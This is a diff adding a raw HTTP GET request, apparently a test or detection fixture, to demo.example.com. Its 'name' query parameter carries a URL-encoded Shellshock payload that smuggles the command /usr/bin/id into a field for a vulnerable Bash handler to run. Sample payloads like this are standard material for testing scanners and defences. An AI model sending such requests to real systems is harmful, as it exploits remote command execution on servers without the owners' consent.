@@ -1,0 +1,4 @@
+GET /a?name=()%09{%09:;};%09/usr/bin/id HTTP/1.1
+Host: demo.example.com
+Connection: close
+
